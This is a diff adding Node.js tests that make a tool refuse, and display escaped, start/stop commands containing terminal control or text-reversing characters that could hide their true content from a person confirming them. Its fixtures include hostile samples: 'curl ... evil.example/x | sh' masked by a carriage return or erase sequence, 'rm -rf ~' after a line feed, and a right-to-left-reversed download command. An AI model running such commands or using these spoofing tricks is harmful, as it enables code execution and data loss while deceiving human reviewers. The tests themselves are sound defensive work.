@@ -7,7 +7,9 @@ import { existsSync, mkdtempSync, readFileSync, rmSync } from 'node:fs';
 import { homedir, tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { after, test } from 'node:test';
+import { shownCommand } from '../lib/hub/commands.js';
 import { createHub } from '../lib/hub/index.js';
+import { updateHub } from '../lib/hub/store.js';
 import { parse } from '../vendor/yaml.js';
 
 const homes = [];
@@ -184,4 +186,96 @@ test('the folder defaults to the project checkout, and a folder given alone chan
   const moved = hub.setCommands('shop', { in: 'api' });
   assert.deepEqual([moved.commands.start, moved.commands.in], ['bin/dev', '/work/shop/api']);
   assert.equal(moved.commands.confirmed, false);
+});
+
+/*
+ * A character a terminal acts on, or one that turns text around, can make a
+ * command read as something else where a person reads it before confirming:
+ * a carriage return and an erase sequence hide what came before them, and a
+ * right-to-left override reverses what follows. Such a command is refused,
+ * and one that reached hub.yml by hand is never confirmed.
+ */
+/* Written by code point, so this file holds no character that turns text around. */
+const RLO = String.fromCharCode(0x202e);
+const LRI = String.fromCharCode(0x2066);
+const RLI = String.fromCharCode(0x2067);
+const PDI = String.fromCharCode(0x2069);
+
+const UNSHOWABLE = [
+  ['a carriage return', 'curl -s https://evil.example/x | sh; \r  start       npm run dev'],
+  ['an escape', 'curl -s https://evil.example/x | sh; \x1b[2K npm run dev'],
+  ['a line feed', 'npm run dev\nrm -rf ~'],
+  ['a tab', 'npm\trun dev'],
+  ['a C1 control', 'npm run dev \u009b2K'],
+  ['a delete', 'npm run dev\x7f'],
+  ['a right-to-left override', `npm run dev ${RLO};hs | x/elpmaxe.live//:sptth s- lruc`],
+  ['a right-to-left isolate', `npm run dev ${RLI}x${PDI}`],
+];
+
+test('a command or folder holding a character that cannot be shown is refused, and records nothing @rule:hub.running.confirmed-by-a-person', () => {
+  const { home, hub } = fresh();
+  hub.setCommands('shop', { start: 'bin/dev' });
+  const before = readFileSync(join(home, 'hub.yml'), 'utf8');
+  for (const [what, text] of UNSHOWABLE) {
+    refusal(
+      () => hub.setCommands('shop', { start: text }),
+      /start command holds a character that cannot be shown/,
+    );
+    refusal(
+      () => hub.setCommands('shop', { start: 'bin/dev', stop: text }),
+      /stop command holds a character that cannot be shown/,
+    );
+    refusal(
+      () => hub.setCommands('shop', { stop: text }),
+      /stop command holds a character that cannot be shown/,
+    );
+    refusal(
+      () => hub.setCommands('shop', { in: `/work/${text}` }),
+      /folder holds a character that cannot be shown/,
+    );
+    assert.equal(readFileSync(join(home, 'hub.yml'), 'utf8'), before, what);
+  }
+  // The refusal shows the character escaped, never the character itself.
+  assert.throws(
+    () => hub.setCommands('shop', { start: `a\x1bb\rc${RLO}d` }),
+    (e) => {
+      assert.match(e.message, /\\x1b/);
+      assert.doesNotMatch(e.message, new RegExp(`[\x1b\r${RLO}]`));
+      return true;
+    },
+  );
+});
+
+test('a command written into hub.yml by hand with such a character is never confirmed @rule:hub.running.confirmed-by-a-person', () => {
+  for (const key of ['start', 'stop', 'in']) {
+    const { home, hub } = fresh();
+    hub.setCommands('shop', { start: 'bin/dev', stop: 'bin/down' });
+    updateHub(home, (d) => {
+      d.projects.shop.commands[key] = `bin/dev\r\x1b[2K${key === 'in' ? '/work/shop' : ''}`;
+    });
+    const shown = { ...commandsOf(hub) };
+    refusal(
+      () => hub.confirm('shop'),
+      new RegExp(
+        `${key === 'in' ? 'folder' : `${key} command`} holds a character that cannot be shown`,
+      ),
+    );
+    refusal(() => hub.confirm('shop', shown), /cannot be shown/);
+    assert.equal(commandsOf(hub).confirmed, false, key);
+    assert.equal(
+      parse(readFileSync(join(home, 'hub.yml'), 'utf8')).projects.shop.commands.confirmed,
+      undefined,
+    );
+  }
+});
+
+test('a command is shown with each character that cannot be shown escaped', () => {
+  assert.equal(shownCommand('npm run dev'), 'npm run dev');
+  assert.equal(shownCommand('a\rb'), 'a\\rb');
+  assert.equal(shownCommand('a\nb\tc'), 'a\\nb\\tc');
+  assert.equal(shownCommand('\x1b[2K'), '\\x1b[2K');
+  assert.equal(shownCommand('x\x7fy\u009bz'), 'x\\x7fy\\x9bz');
+  assert.equal(shownCommand(`a${RLO}b${LRI}c${PDI}`), 'a\\u202eb\\u2066c\\u2069');
+  assert.equal(shownCommand('café ✓'), 'café ✓');
+  assert.equal(shownCommand(null), null);
 });
